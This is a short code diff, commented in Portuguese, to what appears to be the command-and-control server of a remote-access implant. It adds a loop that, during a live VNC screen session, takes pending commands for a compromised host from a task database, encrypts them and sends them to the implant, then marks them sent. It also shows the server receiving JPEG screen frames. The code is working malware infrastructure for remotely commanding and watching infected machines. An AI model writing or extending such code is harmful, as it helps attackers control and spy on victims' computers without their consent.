@@ -110,6 +110,21 @@ async def handle_implant(reader: asyncio.StreamReader,
                     from .crypto import crypt_buf
                     writer.write(struct.pack(">I", len(inp)) + crypt_buf(inp))
                     await writer.drain()
+                # tarefas enfileiradas durante o VNC: escape X + texto
+                # (o implante processa via streamCommandHook e responde)
+                while True:
+                    row = db.q("SELECT id, command FROM tasks WHERE "
+                               "host_id=? AND status='pending' ORDER BY "
+                               "id ASC LIMIT 1", (host_id,))
+                    if not row:
+                        break
+                    from .crypto import crypt_buf
+                    esc = b"X" + row[1].encode()
+                    writer.write(struct.pack(">I", len(esc)) +
+                                 crypt_buf(esc))
+                    await writer.drain()
+                    db.q("UPDATE tasks SET status='sent' WHERE id=?",
+                         (row[0],))
                 try:
                     frame = await asyncio.wait_for(
                         _read_jpeg_frame(reader), timeout=60.0)
